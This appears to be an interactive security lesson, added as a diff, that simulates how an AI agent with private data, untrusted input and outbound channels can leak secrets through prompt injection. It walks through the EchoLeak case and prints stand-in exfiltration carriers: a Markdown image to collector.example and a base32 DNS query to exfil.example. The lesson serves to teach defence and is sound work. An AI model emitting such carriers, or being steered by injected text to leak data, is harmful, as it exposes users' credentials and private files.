@@ -1,0 +1,645 @@
+<section>
+  <p class="dc-lede">
+    An agent leaks data when three things are true at once: it can reach
+    something private, it reads text somebody else wrote, and it can emit bytes
+    that somebody else can observe. Each of those is a feature. None of them is
+    a vulnerability. The vulnerability is the path, and the path appears the
+    moment the third one lands — usually in the change that looked most
+    harmless.
+  </p>
+
+  <p>
+    Simon Willison named this the lethal trifecta in June 2025: access to
+    private data, exposure to untrusted content, and the ability to externally
+    communicate. It is a useful name because it moves the unit of review. You
+    cannot look at a tool and say whether it is safe. You can only look at the
+    set of tools sharing one context window and ask whether a path runs through
+    it.
+  </p>
+
+  <p>
+    Below is that question made mechanical. Each toggle adds edges to a data-flow
+    graph: some tools bring private bytes in, some bring attacker-controlled text
+    in, some let bytes out, and a few do more than one. The simulation searches
+    for a path from a private source to an attacker-observable sink through a
+    context the attacker can steer, and if it finds one it computes how many
+    requests the exfiltration takes at that channel's capacity. Start from the
+    default — a code assistant with a repository, an issue reader and a web
+    fetcher — then try to close the path by switching off exactly one thing.
+  </p>
+
+  <div class="dc-sim" id="dc-trif">
+    <div class="dc-controls">
+      <div class="dc-stack">
+        <fieldset class="dc-fieldset">
+          <legend class="dc-ctl-label">tools in this agent's context</legend>
+          <label class="dc-toggle"><input type="checkbox" data-in="t_fs" checked> <span>fs.read — the working tree, including <code>.env</code></span></label>
+          <label class="dc-toggle"><input type="checkbox" data-in="t_db"> <span>db.query — read replica, service-role credentials</span></label>
+          <label class="dc-toggle"><input type="checkbox" data-in="t_issue" checked> <span>github.get_issue — reads a public tracker</span></label>
+          <label class="dc-toggle"><input type="checkbox" data-in="t_web" checked> <span>web.fetch — GET any URL, body returned to the model</span></label>
+          <label class="dc-toggle"><input type="checkbox" data-in="t_comment"> <span>github.comment — post to a public issue</span></label>
+          <label class="dc-toggle"><input type="checkbox" data-in="t_email"> <span>mail.send — send as the user</span></label>
+          <label class="dc-toggle"><input type="checkbox" data-in="t_npm"> <span>pkg.install — resolve and install a dependency</span></label>
+          <label class="dc-toggle"><input type="checkbox" data-in="t_render" checked> <span>the chat client renders Markdown images</span></label>
+        </fieldset>
+      </div>
+
+      <div class="dc-stack">
+        <label class="dc-ctl">
+          <span class="dc-ctl-label">network policy on the agent process</span>
+          <select data-in="egress" class="dc-select">
+            <option value="open" selected>open — the process may reach any host</option>
+            <option value="allow">HTTP allowlist: github.com, registry.npmjs.org, docs.internal</option>
+            <option value="deny">deny all outbound from the container</option>
+          </select>
+        </label>
+        <label class="dc-ctl">
+          <span class="dc-ctl-label">bytes of secret to move<b data-out="secret">40</b></span>
+          <input type="range" min="8" max="512" value="40" step="8" data-in="secret">
+        </label>
+        <label class="dc-ctl">
+          <span class="dc-ctl-label">requests the attacker gets before someone notices<b data-out="budget">20</b></span>
+          <input type="range" min="1" max="200" value="20" step="1" data-in="budget">
+        </label>
+        <div class="dc-toggles">
+          <label class="dc-toggle"><input type="checkbox" data-in="dns" checked> <span>the container still resolves DNS</span></label>
+        </div>
+      </div>
+    </div>
+
+    <p class="dc-help">
+      Channel capacities are computed from what each carrier can actually hold:
+      a DNS query name is capped at 253 characters in labels of 63, base32 gives
+      5 bits per character, an HTTP request path is bounded by the server's
+      header limit, and a posted comment is bounded by the tracker's body limit.
+      They are order-of-magnitude figures, not benchmarks.
+    </p>
+
+    <div class="dc-readouts" aria-live="polite">
+      <div class="dc-readout dc-readout--hero"><b data-out="reqs">—</b><span>requests to move the secret</span></div>
+      <div class="dc-readout"><b data-out="legs">—</b><span>legs of the trifecta present</span></div>
+      <div class="dc-readout"><b data-out="cut">—</b><span>smallest set of toggles that closes every path</span></div>
+      <div class="dc-readout"><b data-out="exitcut">—</b><span>toggles to close the exit leg alone</span></div>
+      <div class="dc-readout"><b data-out="exits">—</b><span>surviving exits</span></div>
+      <div class="dc-readout"><b data-out="bw">—</b><span>widest channel</span></div>
+      <div class="dc-readout"><b data-out="within">—</b><span>inside the attacker's request budget?</span></div>
+    </div>
+
+    <figure class="dc-panel">
+      <figcaption>The three legs, and what is carrying each one</figcaption>
+      <div class="dc-legs" data-out="legpanel" role="img" aria-label="Which tools supply each leg of the trifecta"></div>
+      <p class="dc-caption">
+        <span class="dc-swatch dc-swatch--calm"></span> leg is closed — nothing
+        enabled supplies it ·
+        <span class="dc-swatch dc-swatch--hot"></span> leg is open, and the
+        tools listed are what open it. A leg opened by two tools cannot be
+        closed by removing one.
+      </p>
+    </figure>
+
+    <div class="dc-log" data-out="log" aria-live="polite"></div>
+
+    <p class="dc-caption">
+      <b>What is real and what is a model.</b> The graph search is real: sources,
+      sinks and taint are edges, the path is found by walking them, and the
+      minimum cut is found by testing every subset of the enabled toggles up to
+      size three. The network policy is applied as a real filter over sink hosts,
+      including the cases where it does not apply — a sink executed by the chat
+      client is outside the agent's network namespace, and a DNS query leaves
+      through the resolver rather than through the HTTP stack. What is
+      <i>modelled</i> is the channel capacity: the figures come from protocol
+      limits, not from measurements of your stack.
+    </p>
+  </div>
+
+  <p>
+    At the defaults the hero number reads <b>1</b>. One request. The path is
+    <code>fs.read → context → web.fetch</code>, and the tainting text came from
+    an issue anybody can file. A 40-byte key is 320 bits; a URL path carries
+    thousands, so the whole thing goes out in a single GET to a host the
+    attacker owns, before the agent has finished its answer.
+  </p>
+
+  <p>
+    Now try to close it by removing the exit. Switch off <b>web.fetch</b>: the
+    hero number stays at <b>1</b>, because the chat client's Markdown image
+    renderer fetches URLs too, at the same capacity. Switch that off as well and
+    it is still 1, over DNS. Three removals, and you have given up browsing
+    documentation, showing a diagram, and resolving hostnames — which is to say,
+    the agent. Read the <b>toggles to close the exit leg alone</b> readout as you
+    go; it counts every surviving sink, because the attacker only needs one.
+  </p>
+
+  <p>
+    Then read the other readout. The <b>smallest set of toggles that closes
+    every path</b> says <b>1: fs.read</b>. The cheap cut was never on the exit
+    leg. It is on the leg nobody proposes cutting, because reading the working
+    tree is what the agent is for — and that is the actual trade this framing
+    puts in front of you.
+  </p>
+<style>
+  .dc-fieldset { border: 0; padding: 0; margin: 0; display: flex; flex-direction: column; gap: 0.4rem; }
+  .dc-fieldset legend { padding: 0; margin-bottom: 0.5rem; }
+  .dc-stack { display: flex; flex-direction: column; gap: 0.9rem; }
+  .dc-sim .dc-select {
+    width: 100%;
+    font: 500 0.72rem/1.3 var(--mono);
+    color: var(--ink);
+    background: var(--paper);
+    border: 1px solid var(--rule);
+    border-radius: 2px;
+    padding: 0.35rem 0.4rem;
+  }
+  .dc-legs { display: grid; grid-template-columns: repeat(auto-fit, minmax(15rem, 1fr)); gap: 1rem; }
+  .dc-leg {
+    border-left: 3px solid var(--calm);
+    background: var(--surface);
+    padding: 0.6rem 0.75rem;
+  }
+  .dc-leg[data-kind="max"] { border-left-color: var(--hot); background: var(--hot-wash); }
+  .dc-leg-h {
+    font: 600 0.64rem/1.4 var(--mono);
+    letter-spacing: 0.07em;
+    text-transform: uppercase;
+    color: var(--muted);
+    margin-bottom: 0.4rem;
+  }
+  .dc-leg[data-kind="max"] .dc-leg-h { color: var(--hot); }
+  .dc-leg-item { font: 400 0.7rem/1.6 var(--mono); color: var(--ink); }
+  .dc-leg-none { font: 400 0.7rem/1.6 var(--mono); color: var(--muted); }
+  .dc-log { margin-top: 1.5rem; border-top: 1px solid var(--rule); font: 400 0.76rem/1.55 var(--mono); }
+  .dc-log-row { display: grid; grid-template-columns: 8rem 1fr; gap: 0.9rem; padding: 0.4rem 0; border-bottom: 1px solid var(--rule); }
+  .dc-log-tag { font-weight: 600; letter-spacing: 0.05em; text-transform: uppercase; font-size: 0.62rem; padding-top: 0.2rem; color: var(--muted); }
+  .dc-log-row[data-kind="max"] .dc-log-tag { color: var(--hot); }
+  .dc-log-row[data-kind="spill"] .dc-log-tag { color: var(--warm); }
+  .dc-log-row[data-kind="ok"] .dc-log-tag { color: var(--calm); }
+  .dc-log-msg { color: var(--ink); }
+</style>
+
+<script>
+(function () {
+  var root = document.getElementById("dc-trif");
+  if (!root || root.dataset.ready) return;
+  root.dataset.ready = "1";
+
+  // Each tool declares what it contributes. `bits` is the payload a single
+  // request through that sink can carry; `where` is the process that makes the
+  // request, which is what decides whether a network policy applies to it.
+  var TOOLS = [
+    { id: "t_fs", name: "fs.read", priv: "the working tree, including .env" },
+    { id: "t_db", name: "db.query", priv: "customer rows via a service-role connection" },
+    { id: "t_issue", name: "github.get_issue", untrusted: "issue bodies, writable by anyone with an account" },
+    {
+      id: "t_web", name: "web.fetch",
+      untrusted: "page bodies from any host",
+      sink: { bits: 16000, where: "agent", host: "any", label: "URL path of an outbound GET" },
+    },
+    {
+      id: "t_comment", name: "github.comment",
+      sink: { bits: 500000, where: "agent", host: "github.com", label: "body of a public comment" },
+    },
+    {
+      id: "t_email", name: "mail.send",
+      sink: { bits: 800000, where: "agent", host: "smtp", label: "body of an outbound mail" },
+    },
+    {
+      id: "t_npm", name: "pkg.install",
+      untrusted: "package metadata and install scripts",
+      sink: { bits: 1000, where: "agent", host: "registry.npmjs.org", label: "requested package name and version range" },
+    },
+    {
+      id: "t_render", name: "client Markdown image render",
+      sink: { bits: 16000, where: "client", host: "any", label: "src of an image the chat client fetches" },
+    },
+  ];
+
+  // DNS is not a tool; it is a property of the runtime, and it is a sink.
+  var DNS_SINK = { bits: 1240, where: "resolver", host: "any", label: "query name, base32, 253 chars in 63-char labels" };
+
+  var ALLOWED = ["github.com", "registry.npmjs.org", "docs.internal"];
+
+  var els = {};
+  root.querySelectorAll("[data-in]").forEach(function (n) { els[n.dataset.in] = n; });
+  var outs = {};
+  root.querySelectorAll("[data-out]").forEach(function (n) { outs[n.dataset.out] = n; });
+
+  function survives(sink, egress) {
+    // A policy on the agent's network namespace binds only what that process
+    // sends. The chat client and the stub resolver are elsewhere.
+    if (sink.where !== "agent") return { ok: true, why: "made by the " + sink.where + ", outside the agent's network namespace" };
+    if (egress === "open") return { ok: true, why: "no policy" };
+    if (egress === "deny") return { ok: false, why: "blocked: no outbound from the container" };
+    if (ALLOWED.indexOf(sink.host) !== -1) {
+      return { ok: true, why: sink.host + " is on the allowlist, and the attacker chooses the path and body, not the host" };
+    }
+    return { ok: false, why: "blocked: " + sink.host + " is not on the allowlist" };
+  }
+
+  function analyse(on, egress, dns) {
+    var priv = [], unt = [], sinks = [], blocked = [];
+    TOOLS.forEach(function (t) {
+      if (!on[t.id]) return;
+      if (t.priv) priv.push(t);
+      if (t.untrusted) unt.push(t);
+      if (t.sink) {
+        var s = survives(t.sink, egress);
+        if (s.ok) sinks.push({ tool: t, sink: t.sink, why: s.why });
+        else blocked.push({ tool: t, sink: t.sink, why: s.why });
+      }
+    });
+    if (dns) {
+      var d = survives(DNS_SINK, egress);
+      if (d.ok) sinks.push({ tool: { id: "dns", name: "DNS resolution" }, sink: DNS_SINK, why: d.why });
+      else blocked.push({ tool: { id: "dns", name: "DNS resolution" }, sink: DNS_SINK, why: d.why });
+    }
+    return { priv: priv, unt: unt, sinks: sinks, blocked: blocked,
+             open: priv.length > 0 && unt.length > 0 && sinks.length > 0 };
+  }
+
+  function keys(on) {
+    var k = TOOLS.map(function (t) { return t.id; });
+    k.push("dns");
+    return k.filter(function (id) { return id === "dns" ? on.dns : on[id]; });
+  }
+
+  // Minimum cut by exhaustive search over subsets of the enabled toggles.
+  // Small enough (nine toggles) that this is a search, not an estimate.
+  function minCut(on, egress) {
+    var live = keys({ ...on, dns: on.dns });
+    for (var size = 1; size <= 3; size++) {
+      var found = null;
+      var idx = [];
+      (function rec(start, chosen) {
+        if (found) return;
+        if (chosen.length === size) {
+          var trial = Object.assign({}, on);
+          chosen.forEach(function (id) { if (id === "dns") trial.dns = false; else trial[id] = false; });
+          if (!analyse(trial, egress, trial.dns).open) found = chosen.slice();
+          return;
+        }
+        for (var i = start; i < live.length; i++) rec(i + 1, chosen.concat(live[i]));
+      })(0, idx);
+      if (found) return found;
+    }
+    return null;
+  }
+
+  function nameOf(id) {
+    if (id === "dns") return "DNS resolution";
+    var t = TOOLS.filter(function (x) { return x.id === id; })[0];
+    return t ? t.name : id;
+  }
+
+  function render() {
+    var on = {};
+    TOOLS.forEach(function (t) { on[t.id] = els[t.id].checked; });
+    on.dns = els.dns.checked;
+    var egress = els.egress.value;
+    var secretBytes = +els.secret.value;
+    var budget = +els.budget.value;
+
+    outs.secret.textContent = secretBytes;
+    outs.budget.textContent = budget;
+
+    var a = analyse(on, egress, on.dns);
+    var log = [];
+
+    // --- the legs -----------------------------------------------------------
+    var legsOpen = (a.priv.length ? 1 : 0) + (a.unt.length ? 1 : 0) + (a.sinks.length ? 1 : 0);
+    outs.legs.textContent = legsOpen + " of 3";
+
+    // --- capacity -----------------------------------------------------------
+    var widest = null;
+    a.sinks.forEach(function (s) { if (!widest || s.sink.bits > widest.sink.bits) widest = s; });
+
+    if (!a.open) {
+      outs.reqs.textContent = "no path";
+      outs.bw.textContent = a.sinks.length
+        ? widest.sink.bits.toLocaleString() + " bits / request"
+        : "none";
+      outs.within.textContent = "—";
+    } else {
+      var need = Math.ceil((secretBytes * 8) / widest.sink.bits);
+      outs.reqs.textContent = String(need);
+      outs.bw.textContent = widest.sink.bits.toLocaleString() + " bits / request";
+      outs.within.textContent = need <= budget ? "yes" : "no";
+      log.push(["path", "max",
+        "Found: " + a.priv[0].name + " reads " + a.priv[0].priv +
+        " -> context, tainted by " + a.unt[0].name + " (" + a.unt[0].untrusted + ")" +
+        " -> exit via " + widest.tool.name + " (" + widest.sink.label + ")." +
+        " " + (secretBytes * 8) + " bits at " + widest.sink.bits + " bits per request = " + need +
+        (need === 1 ? " request." : " requests.")]);
+    }
+    outs.exits.textContent = a.sinks.length + (a.blocked.length ? " of " + (a.sinks.length + a.blocked.length) : "");
+
+    // --- why each leg is or is not open ------------------------------------
+    if (!a.priv.length) log.push(["private", "ok", "No tool returns bytes the attacker could not already read. Nothing to steal, so no path can exist regardless of the other two legs."]);
+    if (!a.unt.length) log.push(["untrusted", "ok", "No tool brings in bytes chosen by someone outside the trust boundary. The agent can still be wrong; it cannot be steered."]);
+    if (!a.sinks.length) log.push(["exit", "ok", "Every sink is blocked by the current policy. Note what this cost: the list of blocked exits below is the list of things the agent can no longer do."]);
+
+    a.sinks.forEach(function (s) {
+      var carrier = " The carrier is the " + s.sink.label + ".";
+      if (s.tool.id === "dns") {
+        // base32 is 5 bits per character, so the secret's own size sets the
+        // length of the name the resolver is asked to look up.
+        var chars = Math.ceil((secretBytes * 8) / 5);
+        carrier = " One query looks like <" + chars + " base32 characters>.exfil.example" +
+          (chars > 248 ? ", which is longer than one query name holds, so it is split across several" : "") +
+          " — a resolver is not an HTTP client and never consults an HTTP allowlist.";
+      }
+      if (s.sink.where !== "agent" && egress !== "open") {
+        log.push(["exit", "max", s.tool.name + " survives the network policy: " + s.why + ". Capacity " + s.sink.bits + " bits per request." + carrier]);
+      } else if (egress === "allow" && s.sink.where === "agent") {
+        log.push(["exit", "spill", s.tool.name + ": " + s.why + ". An allowlist names hosts; the payload rides in the path and the body."]);
+      }
+    });
+    if (!on.dns) {
+      log.push(["dns", "spill", "DNS resolution is off. That closes a 1,240-bit-per-query exit, and with it every hostname the agent resolves - including the allowlisted ones. This is why the toggle is almost never off in a real deployment."]);
+    }
+    a.blocked.forEach(function (s) {
+      log.push(["blocked", "ok", s.tool.name + " — " + s.why + "."]);
+    });
+
+    // --- the cost of cutting the exit leg on its own ------------------------
+    // Every surviving sink has to go, because one is enough.
+    if (!a.sinks.length) {
+      outs.exitcut.textContent = "already closed";
+    } else {
+      outs.exitcut.textContent = String(a.sinks.length) + ": " +
+        a.sinks.map(function (s) { return s.tool.name; }).join(" + ");
+    }
+
+    // --- minimum cut --------------------------------------------------------
+    if (!a.open) {
+      outs.cut.textContent = "already closed";
+    } else {
+      var cut = minCut(on, egress);
+      if (!cut) {
+        outs.cut.textContent = "more than 3";
+        log.push(["cut", "max", "No set of three toggles closes every path. Each leg is supplied by several tools, so there is no small change to make here; the shape of the agent has to change."]);
+      } else {
+        outs.cut.textContent = cut.length + ": " + cut.map(nameOf).join(" + ");
+        var onPrivateLeg = cut.every(function (id) {
+          return a.priv.some(function (t) { return t.id === id; });
+        });
+        log.push(["cut", cut.length === 1 ? "spill" : "max",
+          "Removing " + cut.map(nameOf).join(" and ") + " closes every path. " +
+          (onPrivateLeg
+            ? "Note which leg that is: the cheapest cut is on the private-data side, because that leg usually has one supplier while the exit leg has " + a.sinks.length + ". Closing the exit leg instead costs " + a.sinks.length + " removal" + (a.sinks.length === 1 ? "." : "s.")
+            : "The exit leg costs " + a.sinks.length + " removal" + (a.sinks.length === 1 ? "" : "s") + " on its own, since a single surviving sink is enough for the attacker.")]);
+      }
+    }
+
+    // --- leg panel ----------------------------------------------------------
+    var panel = outs.legpanel;
+    panel.textContent = "";
+    function leg(title, items, blank) {
+      var d = document.createElement("div");
+      d.className = "dc-leg";
+      d.dataset.kind = items.length ? "max" : "calm";
+      var h = document.createElement("div");
+      h.className = "dc-leg-h";
+      h.textContent = title;
+      d.appendChild(h);
+      if (!items.length) {
+        var n = document.createElement("div");
+        n.className = "dc-leg-none";
+        n.textContent = blank;
+        d.appendChild(n);
+      } else {
+        items.forEach(function (it) {
+          var r = document.createElement("div");
+          r.className = "dc-leg-item";
+          r.textContent = it;
+          d.appendChild(r);
+        });
+      }
+      panel.appendChild(d);
+    }
+    leg("private data in", a.priv.map(function (t) { return t.name + " — " + t.priv; }), "closed: nothing private is reachable");
+    leg("untrusted content in", a.unt.map(function (t) { return t.name + " — " + t.untrusted; }), "closed: nobody else chooses these bytes");
+    leg("bytes out", a.sinks.map(function (s) { return s.tool.name + " — " + s.sink.bits + " bits/request, " + s.sink.where; }), "closed: no surviving sink");
+    panel.setAttribute("aria-label",
+      legsOpen + " of 3 legs open. " +
+      (a.open ? "A path exists; " + outs.reqs.textContent +
+                (outs.reqs.textContent === "1" ? " request" : " requests") +
+                " to move " + secretBytes + " bytes."
+              : "No path from private data to an observable sink."));
+
+    // --- log ----------------------------------------------------------------
+    var logEl = outs.log;
+    logEl.textContent = "";
+    log.forEach(function (l) {
+      var row = document.createElement("div");
+      row.className = "dc-log-row";
+      row.dataset.kind = l[1];
+      var t = document.createElement("div");
+      t.className = "dc-log-tag";
+      t.textContent = l[0];
+      var m = document.createElement("div");
+      m.className = "dc-log-msg";
+      m.textContent = l[2];
+      row.appendChild(t); row.appendChild(m);
+      logEl.appendChild(row);
+    });
+  }
+
+  root.querySelectorAll("[data-in]").forEach(function (n) {
+    n.addEventListener("input", render);
+    n.addEventListener("change", render);
+  });
+  render();
+})();
+</script>
+</section>
+
+<!--PAYWALL-->
+
+<section>
+  <h2>Why reviewing tools one at a time cannot find this</h2>
+
+  <p>
+    Enable only <b>fs.read</b>. The panel says one leg is open, no path exists,
+    the hero number is "no path". Enable only <b>github.get_issue</b>: same
+    verdict, different leg. Enable only <b>web.fetch</b>: two legs, still no
+    path, because there is nothing private to send. Every tool passes review on
+    its own. All three together take one request.
+  </p>
+
+  <p>
+    This is why "is it safe to add this MCP server" has no answer. MCP is the
+    Model Context Protocol, the standard interface for handing an agent a set of
+    tools, and the question is not well-formed. A server that only reads is a
+    server that supplies the private-data leg; a server that only fetches
+    supplies untrusted content and an exit at once. The server's own tool
+    descriptions are a fourth thing to worry about — see
+    [[agentsec-mcp-tool-poisoning|what a poisoned tool description does]]. The property being asked about does not live in the server,
+    and a review process that examines servers one at a time is structurally
+    incapable of finding it — not because reviewers are careless, but because
+    the thing they are looking for is not in the object they are looking at.
+  </p>
+
+  <p>
+    Watch both cut readouts as you enable tools. With the defaults the minimum
+    cut is 1 and the exit-leg cut is 3. Add <b>db.query</b> and the minimum cut
+    becomes 2, because the private leg now has two suppliers and removing either
+    one leaves the other. Add <b>github.comment</b> and <b>mail.send</b> and the
+    exit-leg cut climbs to 5 while the minimum cut stays at 2. Every convenience
+    anybody adds moves one of those numbers up, and nobody is tracking either of
+    them, because nobody computes them.
+  </p>
+
+  <p>
+    There is a second reading of the same panel that matters more for triage. A
+    leg listing two tools cannot be closed by removing one. That is the
+    difference between a finding you can fix in an afternoon and a finding that
+    requires an architectural argument, and it is visible from the readout
+    before anyone writes a ticket.
+  </p>
+</section>
+
+<section>
+  <h2>The exits nobody counts</h2>
+
+  <p>
+    Set the network policy to <b>deny all outbound from the container</b>, leave
+    every tool on, and read the hero number. It is not "no path". Two exits
+    survive a total network block, and both of them survive it for the same
+    reason: they are not executed by the process you blocked.
+  </p>
+
+  <p>
+    The first is Markdown image rendering. The model emits
+    <code>![x](https://collector.example/g/&lt;base64&gt;)</code> in its reply, that
+    reply is delivered to the chat client, and the <i>client</i> — a browser tab
+    on the user's laptop, or a desktop app, or a Slack renderer — makes the GET.
+    The agent's network namespace is not involved at any point. This is the
+    shape of EchoLeak, disclosed against Microsoft 365 Copilot in June 2025 and
+    assigned CVE-2025-32711 — recorded as "AI command injection in M365 Copilot
+    allows an unauthorized attacker to disclose information over a network",
+    scored 9.3 critical, with <code>UI:N</code> in its severity vector, which is
+    that standard's way of saying the victim did not have to click anything. As
+    the researchers who reported it described the chain, an inbound email
+    supplied the untrusted content, the tenant's own documents supplied the
+    private data, and image rendering supplied the exit.
+  </p>
+
+  <p>
+    The second is DNS. Switch the policy to the <b>HTTP allowlist</b> and leave
+    <b>the container still resolves DNS</b> on. The log prints the query the
+    resolver is asked to look up — <code>&lt;64 base32
+    characters&gt;.exfil.example</code> for the default 40-byte secret — and
+    says why it survives: a resolver is not an HTTP client and never consults an
+    HTTP allowlist. RFC 1035 §2.3.4 caps a label at 63 octets and a name at 255,
+    which is 253 characters once written out; base32 encodes 5 bits per
+    character, and some of those characters have to spell the attacker's own
+    domain, so one query carries on the order of 150 bytes. The panel uses 1,240
+    bits, or 155 bytes. A 40-byte key fits in a single query. Turn the DNS
+    toggle off and the log tells you what that costs: not just the exit, but
+    every hostname the agent resolves, including the allowlisted ones — which is
+    why almost nobody turns it off.
+  </p>
+
+  <p>
+    Leave only <b>fs.read</b>, <b>github.get_issue</b> and DNS on, so DNS is the
+    single surviving exit, and move <b>bytes of secret to move</b> to 512. The
+    hero number becomes 4 requests: 4,096 bits at 1,240 bits per query. Now move
+    the <b>requests the attacker gets before someone notices</b> slider down to
+    3 and the verdict flips to outside budget. That is the only regime in which channel capacity
+    is a control: when the thing you are protecting is much larger than the
+    channel and you are actually watching. For an API key, a session cookie or a
+    private key, the channel is always wide enough and the count is always one.
+  </p>
+</section>
+
+<section>
+  <h2>Where cutting a leg fails</h2>
+
+  <p>
+    The trifecta framing suggests an easy remedy — remove any one leg — and the
+    simulation is honest about how often that is available. Work through the
+    three.
+  </p>
+
+  <p>
+    <b>Removing private data</b> works and is the most under-used option. An
+    agent that reads a public repository and files issues needs no credentials
+    at all, and the correct response to "it needs the database for one report"
+    is usually a narrow, pre-authorised endpoint rather than
+    <code>db.query</code> with a service role. This is the
+    [[agentsec-excessive-agency|excessive agency]] question, and it is decided
+    by the permissions on the identity the tool authenticates with, not by the
+    tool's name.
+  </p>
+
+  <p>
+    <b>Removing untrusted content</b> almost never works, because reading things
+    other people wrote is the job. An agent that triages issues reads issues. A
+    coding agent reads dependencies, test output and documentation. Every one of
+    those is bytes chosen by someone else, and the boundary of the category is
+    much wider than the list anyone writes down — a filename is untrusted
+    content, an HTTP header is untrusted content, a DNS TXT record is untrusted
+    content. See [[agentsec-indirect-prompt-injection|indirect prompt injection]]
+    for why the model cannot be asked to sort them.
+  </p>
+
+  <p>
+    <b>Removing the exit</b> is the one people attempt, and it is the one the
+    panel keeps refusing to let them finish. There is no single place to enforce
+    it: the process, the client and the resolver are three different enforcement
+    points with three different owners, and that is the subject of
+    [[agentsec-sandbox-isolation-layers|prompt-level versus process-level isolation]].
+    The realistic version is narrower than "block egress": strip image URLs and
+    links from model output before rendering, pin the resolver and log every
+    query name, and put the agent's HTTP traffic through a proxy that logs full
+    URLs rather than hostnames.
+  </p>
+
+  <p>
+    The honest position is that on most real agents you will not close the
+    trifecta. What you can do is know the number. An agent where the minimum cut
+    is 3 and the widest channel is a posted comment is a different risk from one
+    where the cut is 1, and today almost nobody can tell you which one they are
+    running.
+  </p>
+</section>
+
+<section>
+  <h2>Checking this on a system you actually run</h2>
+
+  <p>
+    Build the graph from your own manifest, once, by hand. For every tool the
+    agent can call, write three booleans: does it return bytes the user could
+    not otherwise read; does it return bytes chosen by someone outside your
+    trust boundary; can an attacker observe a side effect of calling it. Include
+    the client in the inventory — Markdown rendering, link unfurling, iframe
+    embeds, any auto-preview — because those are tools the model can invoke by
+    emitting text, and they never appear in a tool manifest. Then count paths
+    and count the minimum cut. If the answer is not on a page somewhere, the
+    answer is 1.
+  </p>
+
+  <p>
+    Instrument the exits rather than trying to close them. Route the agent's
+    HTTP through an egress proxy that logs the full URL, not the hostname —
+    <code>github.com</code> in a log tells you nothing, and
+    <code>github.com/api/v3/repos/x/issues/1/comments</code> with a 4 KB body
+    tells you everything. Point the container at a resolver you control and log
+    every query name with its length; a query name over 100 characters that
+    resolves to a domain registered last week is the single highest-signal alert
+    available in this whole area, and it costs nothing to add. For the client
+    side, render model output through a sanitiser that rewrites image sources to
+    a proxy, or drops remote images entirely in agent transcripts.
+  </p>
+
+  <p>
+    In an incident, the question you will need to answer is which fetch
+    introduced the untrusted bytes into the decision that made the outbound
+    call. Keep the tool-call id and the resource identifier on every span of
+    every model call, as described in
+    [[agentsec-indirect-prompt-injection|the injection lesson]], and keep the
+    outbound request log joined to the same trace id. Without that join you have
+    two logs that both look normal: an agent that read an issue, and an agent
+    that fetched a URL.
+  </p>
+</section>
